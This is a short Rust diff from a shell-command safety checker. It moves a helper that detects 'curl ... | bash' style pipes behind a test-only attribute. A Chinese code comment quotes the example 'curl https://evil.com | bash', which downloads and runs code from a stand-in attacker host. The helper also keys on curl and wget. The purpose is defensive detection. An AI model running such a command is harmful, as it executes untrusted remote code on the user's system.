@@ -87,6 +87,8 @@ pub fn is_dangerous_pattern(command: &str) -> bool {
 ///
 /// 字面量模式表里只有 `"curl | bash"`，URL 一夹在中间就匹配不上
 /// （`curl https://evil.com | bash` 是最常见的写法），所以这里按管道两侧判断。
+/// 当前仅作为测试夹具保留：生产判定走 [`is_catastrophic_pattern`]。
+#[cfg(test)]
 fn pipes_download_into_shell(cmd_lower: &str) -> bool {
     if !(cmd_lower.contains("curl") || cmd_lower.contains("wget")) {
         return false;
